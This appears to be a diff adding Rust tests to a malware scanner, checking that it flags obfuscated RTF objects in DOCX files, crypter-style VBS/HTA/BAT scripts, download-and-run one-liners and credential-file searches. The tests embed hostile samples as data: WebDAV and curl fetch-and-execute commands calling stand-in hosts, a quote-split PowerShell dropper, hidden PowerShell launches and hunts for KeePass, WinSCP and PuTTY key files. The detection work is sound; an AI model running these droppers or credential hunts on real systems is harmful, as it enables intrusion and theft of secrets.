@@ -1773,6 +1773,86 @@ fn ignored_setting_finding_stays_muted_but_others_do_not() {
 }
 
 #[test]
+fn rtf_chunk_inside_docx_is_checked() {
+    let s = sigs(None);
+    let mut sc = engine::Scanners::new(&s);
+    // Formbook/Remcos: a plain docx whose aFChunk is an RTF with junk control words through the object's hex
+    let rtf = b"{\\rtf1{\\*\\svb 504B0304}{\\object\\objemb\\objw2\\objdata0105\\ufefe\\fi-55107118747031239201759270916012 0000{\\v\\PNHWQANLZ}02000000}}";
+    let mut z = zip::ZipWriter::new(std::io::Cursor::new(vec![]));
+    for (n, d) in [("word/document.xml", &b"<w:document/>"[..]), ("word/culpt.rtf", &rtf[..])] {
+        z.start_file(n, zip::write::SimpleFileOptions::default()).unwrap();
+        z.write_all(d).unwrap();
+    }
+    let docx = z.finish().unwrap().into_inner();
+    let f: Vec<String> = engine::check_bytes(&docx, "invoice.docx", &s, &mut sc).into_iter().map(|f| f.name).collect();
+    assert!(f.iter().any(|n| n.contains("RTF object data is obfuscated")), "{f:?}");
+}
+
+#[test]
+fn crypter_tricks_in_vbs_hta_bat_are_flagged() {
+    use crate::script::tricks;
+    let decoded = |d: &str, ext| tricks(d.as_bytes(), ext).iter().any(|h| h.contains("decodes"));
+    let made = |d: &str, ext| tricks(d.as_bytes(), ext).iter().any(|h| h.contains("Machine-obfuscated"));
+    // GuLoader: the Run call is itself assembled and executed
+    assert!(decoded("Set s = CreateObject(\"WScript.Shell\")\nexecute \"h = s.R\" & chr(116+k) & \"n(a, 0)\"\n", ".vbs"));
+    // Remcos: characters xor-decoded
+    assert!(decoded("b = b & Chr(nitid Xor pinak)\n", ".vbs"));
+    // AgentTesla: the object's name is decoded
+    assert!(decoded("Set o = CreateObject(FlatNotice7380(\"{?I@M\", \"(\\;)=F\"))\n", ".vbs"));
+    let dims: String = (0..20).map(|i| format!("Dim TempTarget{}, FlatQueue{}\n", 4000 + i, 9000 + i)).collect();
+    assert!(made(&dims, ".vbs"));
+    assert!(made("<html><script>var f=String[\"fromC\"+\"harCode\"];var s=\"118097114\";</script>", ".hta"));
+    let chopped: String = (0..60).map(|i| format!("set \"a{i}=el%hxy4o%3%rozw%2\"\n")).collect();
+    assert!(made(&chopped, ".bat"));
+    // hand-written scripts stay quiet
+    let admin = "Set fso = CreateObject(\"Scripting.FileSystemObject\")\nExecuteGlobal fso.OpenTextFile(\"lib.vbs\").ReadAll\n\
+        Dim strName, objShell, i\nSet objShell = CreateObject(\"WScript.Shell\")\nobjShell.Run \"notepad.exe\", 1\nc = Chr(65)\n";
+    assert!(tricks(admin.as_bytes(), ".vbs").is_empty(), "{:?}", tricks(admin.as_bytes(), ".vbs"));
+    let build: String = (0..200).map(|i| format!("copy \"%SRC%\\file{i}.dll\" \"%OUT%\\bin\\\"\nset PATH=%PATH%;%ROOT%\\tools\n")).collect();
+    assert!(tricks(build.as_bytes(), ".bat").is_empty());
+    // the same text in an app's JavaScript is not looked at
+    assert!(tricks(dims.as_bytes(), ".js").is_empty());
+}
+
+#[test]
+fn shortcut_and_oneliner_tricks_are_flagged() {
+    let hit = |c: &[u8], what: &str| crate::script::check(c).iter().any(|h| h.contains(what));
+    assert!(hit(b"C:\\Windows\\System32\\winrm.cmd &s^tart \\\\lai.example.help@SSL\\webdav\\1.txt &call \\\\lai.example.help@SSL\\webdav\\49.cmd", "WebDAV"));
+    assert!(hit(b"ssh.exe -q -o \"StrictHostKeyChecking=no\" -o \"PermitLocalCommand=yes\" -o \"LocalCommand=scp root@203.0.113.9:/s.html x\"", "ssh"));
+    assert!(hit(b"conhost.exe --headless cmd /c cd /d %TEMP% & curl.exe -o t.tar.gz x", "hidden console"));
+    // quote-split keywords are put back together, and that itself is a tell
+    let c = b"-w 1 $a='https:';iw''r $a//x.example/gd/b4 -o $b\\PICT.pdf;s''ap''s $b\\PICT.pdf";
+    assert!(hit(c, "Downloads and runs code") && hit(c, "Obfuscated"), "{:?}", crate::script::check(c));
+    assert!(hit(b"curl -sf -o \"%D%\\setup.exe\" https://x.example/a.exe\nstart \"\" /b \"%D%\\setup.exe\"", "Downloads and runs code"));
+    assert!(hit(b"Set h = CreateObject(\"MSXML2.XMLHTTP\")\nSet s = CreateObject(\"ADODB.Stream\")\ns.SaveToFile p\nsh.Run p", "Downloads and runs code"));
+    // a plain 'it''s' in a string is not a split keyword
+    assert!(crate::script::check(b"Write-Host 'it''s fine'").is_empty());
+}
+
+#[test]
+fn intruder_password_hunts_are_flagged() {
+    for cmd in [&b"Get-ChildItem C:\\Users -Recurse -Include 'confCons.xml','WinSCP.ini','*.kdbx'"[..],
+                b"$paths += (Get-ChildItem 'C:\\Temp' -Filter '*.ppk' -Force)",
+                b"[DllImport(\"advapi32.dll\")] public static extern bool CredEnumerate(string f, int fl, out int c, out IntPtr p);"] {
+        assert!(crate::script::check(cmd).iter().any(|h| h.contains("passwords")), "{}", String::from_utf8_lossy(cmd));
+    }
+    // opening one named vault is what KeePass helpers do
+    assert!(crate::script::check(b"Open-KeePassDatabase -Path \"$env:USERPROFILE\\vault.kdbx\"").is_empty());
+}
+
+#[test]
+fn script_padded_past_size_limits_is_still_checked() {
+    let s = sigs(None);
+    let code = "Set o = CreateObject(\"WScript.Shell\")\r\no.Run \"powershell -NoProfile -WindowStyle Hidden -Command whoami\", 0\r\n";
+    let padded = format!("{}{code}", "' just a comment line to make the file large\r\n".repeat(140_000));
+    assert!(padded.len() > 6 << 20);
+    let names = |n| engine::check_bytes(padded.as_bytes(), n, &s, &mut engine::Scanners::new(&s)).into_iter().map(|f| f.name).collect::<Vec<_>>();
+    assert!(names("drop.vbs").iter().any(|n| n.contains("Hidden PowerShell")), "{:?}", names("drop.vbs"));
+    // a big .js is an app bundle: still left alone
+    assert!(names("bundle.js").is_empty(), "{:?}", names("bundle.js"));
+}
+
+#[test]
 fn bytes_in_memory_are_checked_like_files() {
     let s = sigs(None);
     let mut sc = engine::Scanners::new(&s);
@@ -1800,7 +1880,7 @@ fn malware_from_stdin() {
              s.deep.iter().map(|r| r.iter().len()).sum::<usize>(), s.ver);
     let mut sc = engine::Scanners::new(&s);
     let mut input = std::io::stdin().lock();
-    let mut frame = |input: &mut dyn Read| -> Option<Vec<u8>> {
+    let frame = |input: &mut dyn Read| -> Option<Vec<u8>> {
         let mut len = [0u8; 4];
         input.read_exact(&mut len).ok()?;
         let mut b = vec![0u8; u32::from_le_bytes(len) as usize];
